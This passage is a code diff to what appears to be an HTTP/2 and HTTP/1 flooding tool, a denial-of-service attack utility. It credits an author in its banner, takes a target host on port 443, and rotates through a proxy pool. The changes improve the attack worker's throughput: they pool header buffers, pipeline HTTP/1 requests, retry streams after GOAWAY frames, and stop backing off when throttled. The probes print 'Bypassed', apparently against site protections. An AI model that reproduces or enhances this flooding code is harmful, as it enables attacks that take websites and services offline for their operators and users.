 
-			throttled := false
-			deadline := time.Now().Add(3 * time.Second)
+		waitLoop:
 			for int(atomic.LoadInt32(&conn.activeStreams))+len(batch) > maxConc {
-				if time.Now().After(deadline) {
-					throttled = true
-					break
+				if conn.isClosed() || conn.hadGoaway() || ctx.Err() != nil {
+					break waitLoop
 				}
 				select {
 				case <-conn.streamDoneCh:
 				case <-ctx.Done():
-					return
+					break waitLoop
 				case <-time.After(100 * time.Millisecond):
 				}
 			}
-			if throttled {
-				for _, p := range batch {
-					if p.tries < MaxRetries {
-						pending = append(pending, p)
-					}
-				}
-				pending = trimPending(pending)
+			if ctx.Err() != nil || conn.isClosed() || conn.hadGoaway() {
 				break
 			}
 
@@ -2098,9 +2309,13 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 					pending = trimPending(pending)
 					break
 				}
-				var pbuf bytes.Buffer
-				conn.encoder.EncodeHeaders(batch[i].headers, &pbuf)
+				pbuf := pbufPool.Get().(*bytes.Buffer)
+				pbuf.Reset()
+				conn.encoder.EncodeHeaders(batch[i].headers, pbuf)
 				buildHeadersFrameSafe(sid, pbuf.Bytes(), &wireBuf, mfs)
+				if pbuf.Cap() <= PBufCapThreshold {
+					pbufPool.Put(pbuf)
+				}
 				batch[i].streamID = sid
 				written++
 			}
@@ -2112,8 +2327,8 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 			atomic.AddInt32(&conn.activeStreams, int32(written))
 
 			if err := conn.writeRaw(wireBuf.Bytes()); err != nil {
-				atomic.AddInt32(&conn.activeStreams, -int32(written))
 				for i := 0; i < written; i++ {
+					conn.signalStreamDone()
 					if batch[i].tries < MaxRetries {
 						pending = append(pending, batch[i])
 					}
@@ -2122,16 +2337,29 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				break
 			}
 
-			lastBatch = batch[:written]
+			for i := 0; i < written; i++ {
+				if len(inFlight) >= MaxInFlightTrack {
+					for k := range inFlight {
+						delete(inFlight, k)
+						break
+					}
+				}
+				inFlight[batch[i].streamID] = batch[i]
+			}
+
+			firstBatch = false
 		}
 
-		if len(lastBatch) > 0 && conn.hadGoaway() {
+		if conn.hadGoaway() {
 			lastID := atomic.LoadUint32(&conn.lastGoawayStream)
-			for _, p := range lastBatch {
-				if p.streamID > lastID && p.tries < MaxRetries {
+			ct := timeCache[rng.Intn(len(timeCache))]
+			for sid, p := range inFlight {
+				if sid > lastID && p.tries < MaxRetries {
+					p.tries++
 					pending = append(pending, p)
 				}
 			}
+			_ = ct
 			pending = trimPending(pending)
 		}
 
@@ -2187,95 +2415,101 @@ func readH1Response(conn net.Conn, reader *bufio.Reader) (int, error) {
 	conn.SetReadDeadline(time.Now().Add(8 * time.Second))
 	defer conn.SetReadDeadline(time.Time{})
 
-	statusLine, err := reader.ReadString('\n')
-	if err != nil {
-		return 0, err
-	}
-	if !strings.HasPrefix(statusLine, "HTTP/") {
-		return 0, fmt.Errorf("bad status line: %q", statusLine)
-	}
-
-	parts := strings.SplitN(strings.TrimSpace(statusLine), " ", 3)
-	if len(parts) < 2 {
-		return 0, fmt.Errorf("bad status line: %q", statusLine)
-	}
-	status, err := strconv.Atoi(parts[1])
-	if err != nil {
-		return 0, err
-	}
-
-	var contentLength int64 = -1
-	var chunked bool
-	var connectionClose bool
-
 	for {
-		hl, err := reader.ReadString('\n')
+		statusLine, err := reader.ReadString('\n')
 		if err != nil {
-			return status, err
+			return 0, err
 		}
-		trimmed := strings.TrimRight(hl, "\r\n")
-		if trimmed == "" {
-			break
+		if !strings.HasPrefix(statusLine, "HTTP/") {
+			return 0, fmt.Errorf("bad status line: %q", statusLine)
 		}
-		lower := strings.ToLower(trimmed)
-		if strings.HasPrefix(lower, "content-length:") {
-			v := strings.TrimSpace(trimmed[len("content-length:"):])
-			if n, err := strconv.ParseInt(v, 10, 64); err == nil {
-				contentLength = n
-			}
-		} else if strings.HasPrefix(lower, "transfer-encoding:") && strings.Contains(lower, "chunked") {
-			chunked = true
-		} else if strings.HasPrefix(lower, "connection:") && strings.Contains(lower, "close") {
-			connectionClose = true
-		}
-	}
 
-	if chunked {
+		parts := strings.SplitN(strings.TrimSpace(statusLine), " ", 3)
+		if len(parts) < 2 {
+			return 0, fmt.Errorf("bad status line: %q", statusLine)
+		}
+		status, err := strconv.Atoi(parts[1])
+		if err != nil {
+			return 0, err
+		}
+
+		var contentLength int64 = -1
+		var chunked bool
+		var connectionClose bool
+
 		for {
-			line, err := reader.ReadString('\n')
+			hl, err := reader.ReadString('\n')
 			if err != nil {
 				return status, err
 			}
-			line = strings.TrimSpace(line)
-			if idx := strings.Index(line, ";"); idx >= 0 {
-				line = line[:idx]
-			}
-			size, err := strconv.ParseInt(line, 16, 64)
-			if err != nil {
-				return status, err
-			}
-			if size == 0 {
-				for {
-					tl, err := reader.ReadString('\n')
-					if err != nil {
-						return status, err
-					}
-					if tl == "\r\n" || tl == "\n" {
-						break
-					}
-				}
+			trimmed := strings.TrimRight(hl, "\r\n")
+			if trimmed == "" {
 				break
 			}
-			if _, err := io.CopyN(io.Discard, reader, size); err != nil {
-				return status, err
+			lower := strings.ToLower(trimmed)
+			if strings.HasPrefix(lower, "content-length:") {
+				v := strings.TrimSpace(trimmed[len("content-length:"):])
+				if n, err := strconv.ParseInt(v, 10, 64); err == nil {
+					contentLength = n
+				}
+			} else if strings.HasPrefix(lower, "transfer-encoding:") && strings.Contains(lower, "chunked") {
+				chunked = true
+			} else if strings.HasPrefix(lower, "connection:") && strings.Contains(lower, "close") {
+				connectionClose = true
 			}
-			reader.ReadString('\n')
 		}
-	} else if contentLength >= 0 {
-		if contentLength > 0 {
-			if _, err := io.CopyN(io.Discard, reader, contentLength); err != nil {
-				return status, err
-			}
-		}
-	} else if status == 204 || status == 304 || (status >= 100 && status < 200) {
-	} else {
-		return status, fmt.Errorf("ambiguous body length")
-	}
 
-	if connectionClose {
-		return status, errConnClose
+		if status >= 100 && status < 200 {
+			continue
+		}
+
+		if chunked {
+			for {
+				line, err := reader.ReadString('\n')
+				if err != nil {
+					return status, err
+				}
+				line = strings.TrimSpace(line)
+				if idx := strings.Index(line, ";"); idx >= 0 {
+					line = line[:idx]
+				}
+				size, err := strconv.ParseInt(line, 16, 64)
+				if err != nil {
+					return status, err
+				}
+				if size == 0 {
+					for {
+						tl, err := reader.ReadString('\n')
+						if err != nil {
+							return status, err
+						}
+						if tl == "\r\n" || tl == "\n" {
+							break
+						}
+					}
+					break
+				}
+				if _, err := io.CopyN(io.Discard, reader, size); err != nil {
+					return status, err
+				}
+				reader.ReadString('\n')
+			}
+		} else if contentLength >= 0 {
+			if contentLength > 0 {
+				if _, err := io.CopyN(io.Discard, reader, contentLength); err != nil {
+					return status, err
+				}
+			}
+		} else if status == 204 || status == 304 {
+		} else {
+			return status, fmt.Errorf("ambiguous body length")
+		}
+
+		if connectionClose {
+			return status, errConnClose
+		}
+		return status, nil
 	}
-	return status, nil
 }
 
 func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg *sync.WaitGroup) {
@@ -2293,20 +2527,31 @@ func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg 
 			continue
 		}
 		disarm := closeOnCancel(ctx, conn)
-		reader := bufio.NewReaderSize(conn, 4096)
+		reader := bufio.NewReaderSize(conn, 8192)
 
 		for ctx.Err() == nil {
-			headers := generateRequest(rng, host, path, cfg, 0)
-			req := h2HeadersToH1(headers, host)
+			ct := timeCache[rng.Intn(len(timeCache))]
+			var batchBuf bytes.Buffer
+			for i := 0; i < H1PipelineDepth; i++ {
+				headers := generateRequest(rng, host, path, cfg, 0, ct)
+				batchBuf.Write(h2HeadersToH1(headers, host))
+			}
 
 			conn.SetWriteDeadline(time.Now().Add(5 * time.Second))
-			if _, err := conn.Write(req); err != nil {
+			if _, err := conn.Write(batchBuf.Bytes()); err != nil {
 				break
 			}
 			conn.SetWriteDeadline(time.Time{})
 
-			_, err := readH1Response(conn, reader)
-			if err != nil {
+			failed := false
+			for i := 0; i < H1PipelineDepth; i++ {
+				_, err := readH1Response(conn, reader)
+				if err != nil {
+					failed = true
+					break
+				}
+			}
+			if failed {
 				break
 			}
 		}
@@ -2343,12 +2588,26 @@ func runAttack(tgt string, dur int) {
 	)
 	probe := func(name string, fn func()) {
 		defer wg.Done()
-		fn()
+		var panicked bool
+		var panicMsg interface{}
+		func() {
+			defer func() {
+				if r := recover(); r != nil {
+					panicked = true
+					panicMsg = r
+				}
+			}()
+			fn()
+		}()
 		probeMu.Lock()
 		probeDone++
 		d := probeDone
 		probeMu.Unlock()
-		fmt.Printf("[ Bypassed ] ▶ [ %-10s ] ▶ [ %d%% ]\n", name, (d*100)/8)
+		if panicked {
+			fmt.Printf("[ Panic ] ▶ [ %-10s ] ▶ [ %v ]\n", name, panicMsg)
+		} else {
+			fmt.Printf("[ Bypassed ] ▶ [ %-10s ] ▶ [ %d%% ]\n", name, (d*100)/8)
+		}
 	}
 	go probe("PMP", func() { cfg.MaxPath = PMP(host, path) })
 	go probe("PMH", func() { cfg.MaxHeader = PMH(host, path) })
@@ -2405,18 +2664,14 @@ func runAttack(tgt string, dur int) {
 	printInfo("Author", "Diz Flyze Ofc              ", "True")
 	printInfo("Target", host, "")
 	printInfo("Port  ", "443                        ", "True")
-	printInfo("Method", fmt.Sprintf("%-24s   ", "H2-FLUX/H1-FLUX"), "True")
-	printInfo("Worker", fmt.Sprintf("%d                       ", Workers), "True")
-	printInfo("Batch ", fmt.Sprintf("%d                         ", BatchSize), "True")
+	printInfo("Method", fmt.Sprintf("%-24s   ", "H2-FLUX"), "True")
 	if len(proxyPool) > 0 {
 		printInfo("Proxy ", fmt.Sprintf("%-27d", len(proxyPool)), "True")
-		printInfo("P-Type", fmt.Sprintf("%-27s", defaultProxyScheme), "True")
+		printInfo("Proto ", fmt.Sprintf("%-27s", defaultProxyScheme), "True")
 	} else {
 		printInfo("Proxy ", "DIRECT             ", "")
 	}
 	printInfo("HTTP  ", fmt.Sprintf("%-24s   ", cfg.HTTPVersion), "True")
-	printInfo("Profiles", fmt.Sprintf("%d/%d                    ", len(cfg.ValidProfiles), len(PFS)), "True")
-	printInfo("OrigRef", fmt.Sprintf("%-24d  ", len(cfg.ValidOriginReferers)), "True")
 	fmt.Printf("%s━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━%s\n", MERAH, HAPUS)
 
 	ctx, cancel := context.WithTimeout(context.Background(), time.Duration(dur)*time.Second)
